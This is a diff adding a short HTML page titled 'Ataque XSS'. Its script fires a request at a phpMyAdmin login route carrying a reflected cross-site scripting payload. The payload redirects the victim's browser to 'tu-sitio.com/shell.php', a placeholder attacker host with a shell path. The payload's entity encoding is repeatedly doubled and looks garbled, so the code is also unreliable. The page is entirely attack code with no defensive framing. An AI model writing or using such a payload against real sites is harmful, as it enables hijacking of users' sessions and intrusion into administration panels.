@@ -1,0 +1,13 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>Ataque XSS</title>
+</head>
+<body>
+  <script>
+    var xhr = new XMLHttpRequest();
+    xhr.open("GET", "https://polaris.tf/phpmyadmin/index.php?route=//login?error=1&amp;amp;amp;amp;amp;message=&amp;amp;amp;amp;lt;script&amp;amp;amp;amp;gt;document.location='https://tu-sitio.com/shell.php';&amp;amp;amp;amp;lt;/script&amp;amp;amp;amp;gt;", true);
+    xhr.send();
+  </script>
+</body>
+</html>
